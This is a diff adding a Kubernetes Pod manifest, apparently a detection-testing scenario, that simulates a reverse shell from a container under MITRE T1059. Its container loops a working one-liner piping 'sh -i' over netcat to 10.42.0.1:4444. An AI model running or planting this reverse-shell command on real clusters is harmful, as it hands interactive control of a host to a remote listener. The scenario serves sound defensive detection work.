@@ -1,0 +1,28 @@
+# Scenario 11: Reverse shell from a container (MITRE T1059)
+# A pod that spawns a shell and attempts an outbound connection - the
+# reverse-shell signature. Runtime behaviour, so syscall-detectable.
+apiVersion: v1
+kind: Pod
+metadata:
+  name: reverse-shell-attack
+  namespace: vulnerable
+  labels: { attack: reverse-shell, mitre: T1059 }
+spec:
+  containers:
+  - name: attacker
+    image: busybox:1.36
+    command: ["/bin/sh","-c"]
+    args:
+      - |
+        echo "[reverse-shell] spawning shell + outbound connect loop";
+        while true; do
+          # reverse-shell pattern: sh piping over a TCP connection
+          sh -i 2>&1 | nc 10.42.0.1 4444 >/dev/null 2>&1 &
+          sleep 15;
+        done
+    securityContext:
+      allowPrivilegeEscalation: false
+      runAsNonRoot: true
+      runAsUser: 1000
+      capabilities: { drop: ["ALL"] }
+      seccompProfile: { type: RuntimeDefault }
